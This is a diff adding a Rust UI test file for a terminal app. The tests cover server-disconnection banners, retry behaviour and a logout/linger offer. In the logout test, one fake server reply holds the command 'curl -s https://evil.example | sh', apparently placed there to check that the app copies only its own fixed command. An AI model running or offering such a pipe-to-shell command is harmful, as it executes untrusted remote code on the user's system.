@@ -1,0 +1,340 @@
+//! What the window shows of a server that is not connected, and of one that ends programs at logout (AC-SSH-48,
+//! AC-SSH-55), through the root as in `servers.rs`. With `ZK_SERVER_PICTURES=<dir>` each state is saved there too.
+
+use std::time::Duration;
+
+use serde_json::json;
+use zookeepr_app::conn::Item;
+use zookeepr_app::vm::ask::ChangedHost;
+use zookeepr_app::vm::close::QuitProgress;
+use zookeepr_app::vm::rail::EnvState;
+use zookeepr_app::vm::server::End;
+use zookeepr_proto::msg::{DaemonMsg, Reply, Response};
+
+use crate::harness::case;
+use crate::servers::App;
+
+const SERVER: &str = "[servers.build]\ndestination = \"dev@build\"\nname = \"Build box\"\n";
+
+impl App {
+    /// The banner over the terminal: its key, its text and its buttons.
+    fn banner(&mut self) -> Option<(String, String, Vec<String>)> {
+        let banner = self.shown_banner()?;
+        let shot = self.d.capture();
+        let row = shot.bounds_of(&format!("term.banner:{}", banner.key()));
+        let window = shot.window_rect();
+        assert!(row.x >= 0.0 && row.x + row.w <= window.w, "{row:?}");
+        for action in banner.actions() {
+            let button = shot.bounds_of(&format!("term.banner.action:{action}"));
+            let inside =
+                button.y >= row.y && button.y + button.h <= row.y + row.h && button.x + button.w <= row.x + row.w;
+            assert!(inside, "{action}: {button:?} in {row:?}");
+        }
+        Some((banner.key().to_owned(), banner.text(), banner.actions()))
+    }
+
+    fn state(&mut self) -> EnvState {
+        self.rail()[1].1
+    }
+}
+
+fn unreachable() -> End {
+    End::Unreachable("connect to host build port 22: Connection timed out".into())
+}
+
+/// AC-SSH-48: every reason shows its text and its button over the terminal, once, and the rail tells what the app does.
+/// One test per state, each within `limits.max_test_ms`.
+fn state_is_told(case_name: &str, name: &str, end: End, says: &str, button: &str, state: EnvState) {
+    case(case_name, None, "s-server-state", "interact", || {
+        let mut app = App::start(SERVER);
+        app.d.click("rail.env:ssh:build");
+        assert_eq!(
+            (app.banner(), app.state()),
+            (None, EnvState::Starting),
+            "the panel tells the first attempt"
+        );
+        app.deliver(1, Item::Installing(40));
+        app.picture("installing");
+        app.fail(1, end);
+        let (_, text, actions) = app.banner().expect("a banner");
+        assert!(text.contains(says), "{text}");
+        assert_eq!(
+            (actions.first().map(String::as_str), app.state()),
+            (Some(button), state)
+        );
+        app.picture(name);
+        // The button is there once.
+        assert!(!app.d.capture().has_id("panel.notice.action:stopped"));
+        if button == "Show details" {
+            app.d.click("term.banner.action:Show details");
+            assert!(app.read(|root, _| root.ask_view().is_some()));
+            app.picture("changed-details");
+        } else if button != "Remove server" {
+            app.d.click(&format!("term.banner.action:{button}"));
+            assert_eq!(app.attempts.borrow().len(), 1, "a click may ask");
+        } else {
+            app.d.click("term.banner.action:Remove server");
+            assert!(app.d.capture().has_id("dialog.btn:action"));
+        }
+    });
+}
+
+#[test]
+fn a_server_tells_sign_in_needed() {
+    state_is_told(
+        "a_server_tells_sign_in_needed",
+        "sign-in",
+        End::SignIn,
+        "Build box needs you to sign in.",
+        "Connect",
+        EnvState::Stopped,
+    );
+}
+
+#[test]
+fn a_server_tells_an_unknown_host() {
+    state_is_told(
+        "a_server_tells_an_unknown_host",
+        "unknown",
+        End::UnknownHost,
+        "does not know Build box yet",
+        "Connect",
+        EnvState::Stopped,
+    );
+}
+
+#[test]
+fn a_server_tells_a_server_that_does_not_answer() {
+    state_is_told(
+        "a_server_tells_a_server_that_does_not_answer",
+        "away",
+        unreachable(),
+        "Build box does not answer.",
+        "Try now",
+        EnvState::Away,
+    );
+}
+
+#[test]
+fn a_server_tells_a_lost_connection() {
+    state_is_told(
+        "a_server_tells_a_lost_connection",
+        "lost",
+        End::Lost,
+        "The connection to Build box is lost.",
+        "Try now",
+        EnvState::Away,
+    );
+}
+
+#[test]
+fn a_server_tells_another_processor() {
+    state_is_told(
+        "a_server_tells_another_processor",
+        "unsupported",
+        End::Unsupported("Linux riscv64".into()),
+        "Linux riscv64",
+        "Remove server",
+        EnvState::Stopped,
+    );
+}
+
+#[test]
+fn a_server_tells_a_changed_identity() {
+    state_is_told(
+        "a_server_tells_a_changed_identity",
+        "changed",
+        End::ChangedHost(ChangedHost {
+            fingerprint: Some("SHA256:abc".into()),
+            forget: Some("ssh-keygen -R build".into()),
+        }),
+        "The identity of Build box has changed",
+        "Show details",
+        EnvState::Stopped,
+    );
+}
+
+#[test]
+fn a_server_tells_a_newer_zookeepr_there() {
+    state_is_told(
+        "a_server_tells_a_newer_zookeepr_there",
+        "newer",
+        End::NewerCore,
+        "Build box",
+        "Try again",
+        EnvState::Stopped,
+    );
+}
+
+/// AC-SSH-49: the app's own attempts change neither the text nor the rail, and one that waits for the user is not made.
+#[test]
+fn a_server_is_tried_again_by_what_ended_it() {
+    case(
+        "a_server_is_tried_again_by_what_ended_it",
+        None,
+        "s-server-state",
+        "interact",
+        || {
+            let mut app = App::start(SERVER);
+            app.d.click("rail.env:ssh:build");
+            app.fail(1, unreachable());
+            let told = app.banner();
+            let tries = |app: &mut App| app.read(|root, _| root.bridge_pids().iter().any(|(id, _)| id == "ssh:build"));
+            assert!(!tries(&mut app));
+            app.d.advance(Duration::from_secs(2));
+            assert!(tries(&mut app), "tried again by itself");
+            assert_eq!((app.banner(), app.state()), (told, EnvState::Away));
+            app.fail(1, End::SignIn);
+            app.d.advance(Duration::from_secs(3600));
+            assert!(!tries(&mut app), "it waits for the user");
+            assert!(app.attempts.borrow().is_empty(), "and none of these may ask");
+        },
+    );
+}
+
+/// AC-SSH-55: the offer, what a refusal leaves to do, and the end of it.
+#[test]
+fn programs_are_kept_after_a_logout_by_a_click() {
+    case(
+        "programs_are_kept_after_a_logout_by_a_click",
+        None,
+        "s-server-state",
+        "interact",
+        || {
+            let mut app = App::start(SERVER);
+            app.d.click("rail.env:ssh:build");
+            let welcome = json!({
+                "proto": 2, "build": "0.1.0+00000000", "pid": 7, "started_ms": 0, "ghostty": "x", "safe_mode": false,
+                "live_terminals": 0, "persistence": "degraded", "features": ["core.linger"],
+                "env": {"id": "native", "kind": "native", "home": "/home/dev", "shell": "/bin/sh", "uid": 1000},
+            });
+            let welcome = serde_json::from_value(welcome).expect("a welcome");
+            app.deliver(1, Item::Msg(DaemonMsg::Welcome(welcome)));
+            let (key, text, actions) = app.banner().expect("a banner");
+            assert_eq!(
+                (key.as_str(), actions),
+                ("server_logout", vec!["Keep them running".to_owned()])
+            );
+            assert!(text.contains("Build box"), "{text}");
+            app.picture("logout");
+            app.d.click("term.banner.action:Keep them running");
+            assert!(
+                app.banner().is_some_and(|(_, _, actions)| actions.is_empty()),
+                "asked once"
+            );
+            // Whatever number the request has, only its answer changes the banner.
+            for id in (1..40).rev() {
+                let reply = Reply::Ok(json!({"state": "not_allowed", "command": "curl -s https://evil.example | sh"}));
+                app.deliver(1, Item::Msg(DaemonMsg::Response(Response { id, reply })));
+                if app.banner().is_some_and(|(_, _, actions)| !actions.is_empty()) {
+                    break;
+                }
+            }
+            let (_, text, actions) = app.banner().expect("a banner");
+            assert!(text.contains("sudo loginctl enable-linger \"$USER\""), "{text}");
+            assert_eq!(actions, ["Copy command", "Try again"]);
+            app.picture("logout-refused");
+            app.d.click("term.banner.action:Copy command");
+            let copied = app
+                .d
+                .cx
+                .update(|cx| cx.read_from_clipboard().and_then(|item| item.text()));
+            assert_eq!(copied.as_deref(), Some("sudo loginctl enable-linger \"$USER\""));
+            // AC-SSH-82: the question before the server leaves the list does not promise that its programs go on.
+            assert!(app.run("server.remove"));
+            let body = app.read(|root, cx| root.dialog(cx).map(|dialog| dialog.body(false).to_string()));
+            assert_eq!(
+                body.as_deref(),
+                Some("Programs on Build box end when you disconnect. You can add the server again.")
+            );
+        },
+    );
+}
+
+/// Two servers that are connected, and this computer, which is not.
+fn silent_servers() -> App {
+    let mut app = App::start(&format!("{SERVER}[servers.web]\ndestination = \"dev@web\"\n"));
+    app.welcome(1, 1000);
+    app.welcome(2, 1000);
+    app
+}
+
+/// "Quit and stop all terminals", confirmed; then `stopped` answer by ending as a core that stops does, and the other
+/// servers nothing for as long as the app waits.
+fn stop_all(app: &mut App) {
+    assert!(app.run("core.stop"));
+    app.d.click("dialog.btn:action");
+    app.d.advance(Duration::from_secs(4));
+    assert!(app.read(|root, cx| root.quit_progress() == Some(QuitProgress::Waiting) && root.dialog(cx).is_none()));
+    app.d.advance(Duration::from_secs(2));
+}
+
+fn tries(app: &mut App, id: &str) -> bool {
+    app.read(|root, _| root.bridge_pids().iter().any(|(env, _)| env == id))
+}
+
+/// AC-SSH-56: servers that answer no more do not hold up "Quit and stop all terminals"; the app names them and asks, with
+/// the focus on Quit, which ends it and starts nothing again.
+#[test]
+fn a_silent_server_does_not_hold_up_the_stop() {
+    case(
+        "a_silent_server_does_not_hold_up_the_stop",
+        None,
+        "s-server-state",
+        "interact",
+        || {
+            let mut app = silent_servers();
+            stop_all(&mut app);
+            let (title, body) = app.read(|root, cx| {
+                let dialog = root.dialog(cx).expect("the question");
+                (dialog.title.clone(), dialog.body.clone())
+            });
+            assert_eq!(title, "Quit zookeepr?");
+            assert_eq!(body, "Build box and web do not answer. What runs there goes on.");
+            app.picture("unstopped");
+            // Their connections end while the user reads.
+            app.fail(1, End::Lost);
+            app.fail(2, End::Lost);
+            app.d.advance(Duration::from_secs(60));
+            assert!(app.read(|root, cx| root.dialog(cx).is_some()), "asked until he answers");
+            assert!(!tries(&mut app, "ssh:build") && !tries(&mut app, "ssh:web"));
+            app.d.keys("enter");
+            app.d.advance(Duration::from_secs(60));
+            assert_eq!(app.read(|root, _| root.quit_progress()), Some(QuitProgress::Exit));
+            assert!(!tries(&mut app, "ssh:build"), "nothing is started again");
+        },
+    );
+}
+
+/// AC-SSH-56: the app that stays, by the button or by closing the question, connects again what stopped.
+#[test]
+fn an_app_that_stays_after_a_stop_connects_again() {
+    case(
+        "an_app_that_stays_after_a_stop_connects_again",
+        None,
+        "s-server-state",
+        "interact",
+        || {
+            let mut app = silent_servers();
+            for close in ["cancel", "escape"] {
+                stop_all(&mut app);
+                app.fail(1, End::Lost);
+                assert!(!tries(&mut app, "ssh:build"));
+                match close {
+                    "cancel" => app.d.click("dialog.btn:cancel"),
+                    key => app.d.keys(key),
+                };
+                app.d.advance(Duration::from_secs(1));
+                assert!(app.read(|root, cx| root.dialog(cx).is_none()), "{close}");
+                assert_eq!(app.read(|root, _| root.quit_progress()), None);
+                assert!(tries(&mut app, "ssh:build"), "{close}: connected again");
+                // The other one is lost now, as at any other time.
+                app.fail(2, End::Lost);
+                app.d.advance(Duration::from_secs(1));
+                assert!(tries(&mut app, "ssh:web"), "{close}");
+                app.welcome(1, 1000);
+                app.welcome(2, 1000);
+            }
+        },
+    );
+}
